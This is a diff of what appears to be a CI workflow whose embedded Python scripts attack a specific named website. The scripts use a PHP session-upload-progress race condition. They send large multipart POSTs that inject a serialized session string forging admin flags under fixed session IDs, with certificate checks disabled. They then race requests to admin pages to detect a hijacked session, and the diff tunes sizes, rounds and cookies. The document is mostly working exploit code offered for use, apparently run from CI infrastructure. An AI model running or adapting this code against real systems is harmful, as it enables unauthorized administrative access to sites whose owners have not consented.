@@ -9,17 +9,17 @@ jobs:
         run: |
           python3 - <<'PY'
           import socket,ssl,time,uuid
-          SID='c0dec0dec0dec0dec0dec0dec0dec0de'
-          val='x|s:4:"temp";admin_logged_in|b:1;is_admin|b:1;authenticated|b:1;logged_in|b:1;login|b:1;uid|i:1;user_id|i:1;userid|i:1;admin_id|i:1;role|s:5:"admin";authorty|s:9:"godfather";authority|s:5:"admin";usrname|s:5:"admin";username|s:5:"admin";admin_username|s:5:"admin";admin_user|s:5:"admin";user|s:5:"admin";x'
+          PSID='c0dec0dec0dec0dec0dec0dec0'; WSID='c0dec0dec0dec0dec0dec0dec0dec0c0'
+          val='x|s:4:"temp";admin_logged_in|b:1;is_admin|b:1;authenticated|b:1;logged_in|b:1;logged|b:1;login|b:1;admin|b:1;uid|i:1;user_id|i:1;userid|i:1;admin_id|i:1;role|s:5:"admin";authorty|s:9:"godfather";authority|s:5:"admin";usrname|s:5:"admin";username|s:5:"admin";admin_username|s:5:"admin";admin_user|s:5:"admin";user|s:5:"admin";x'
           ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
-          time.sleep(15)
-          for rnd in range(18):
+          time.sleep(10)
+          for rnd in range(24):
             boundary='----race'+uuid.uuid4().hex
             pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
                  f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="big.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
             tail=f'\r\n--{boundary}--\r\n'.encode()
-            total=32*1024*1024; file_len=total-len(pre)-len(tail)
-            headers=(f'POST /admin/login.php HTTP/1.1\r\nHost: mining.aipopo.click\r\nUser-Agent: Mozilla/5.0\r\nCookie: server_session_cdc7e138={SID}\r\nContent-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+            total=8*1024*1024; file_len=total-len(pre)-len(tail)
+            headers=(f'POST /admin/login.php HTTP/1.1\r\nHost: mining.aipopo.click\r\nUser-Agent: Mozilla/5.0\r\nCookie: PHPSESSID={PSID}; server_session_cdc7e138={WSID}\r\nContent-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
             try:
               s=ctx.wrap_socket(socket.create_connection(('mining.aipopo.click',443),timeout=20),server_hostname='mining.aipopo.click')
               s.sendall(headers+pre)
@@ -42,8 +42,8 @@ jobs:
         run: |
           python3 - <<'PY'
           import requests,urllib3,time,concurrent.futures,threading
-          urllib3.disable_warnings(); SID='c0dec0dec0dec0dec0dec0dec0dec0de'; A='https://mining.aipopo.click'; W='https://wss.aipopo.click'
-          ck=f'server_session_cdc7e138={SID}'; start=time.time(); stop=time.time()+110; found=threading.Event(); count={}
+          urllib3.disable_warnings(); PSID='c0dec0dec0dec0dec0dec0dec0'; WSID='c0dec0dec0dec0dec0dec0dec0dec0c0'; A='https://mining.aipopo.click'; W='https://wss.aipopo.click'
+          ck=f'PHPSESSID={PSID}; server_session_cdc7e138={WSID}'; start=time.time(); stop=time.time()+110; found=threading.Event(); count={}
           urls=[(A+'/admin/users.php','admin'),(A+'/admin/','adminroot'),(W+'/private/check_table.php','table')]
           def worker(idx):
             i=0
